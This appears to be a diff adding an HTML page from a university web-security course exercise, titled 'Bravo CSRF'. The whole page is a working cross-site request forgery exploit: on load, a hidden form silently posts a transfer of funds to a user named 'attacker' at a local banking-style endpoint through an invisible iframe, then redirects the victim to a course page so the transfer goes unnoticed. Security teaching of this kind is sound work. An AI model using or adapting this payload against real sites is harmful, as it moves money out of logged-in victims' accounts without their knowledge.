@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Bravo CSRF</title>
+</head>
+<body>
+
+    <!-- Invisible target frame -->
+    <iframe
+        id="bg_target"
+        name="bg_target"
+        hidden>
+    </iframe>
+
+    <!-- Hidden form -->
+    <form
+        id="transferForm"
+        action="http://localhost:3000/post_transfer"
+        method="post"
+        target="bg_target"
+        hidden>
+
+        <input type="hidden" name="destination_username" value="attacker">
+        <input type="hidden" name="quantity" value="10">
+    </form>
+
+    <script>
+        const form = document.querySelector("#transferForm");
+
+        form.submit();
+
+        window.setTimeout(() => {
+            location.assign(
+                "http://sharif.edu/~kharrazi/courses/40441-011/"
+            );
+        }, 1000);
+    </script>
+
+</body>
+</html>
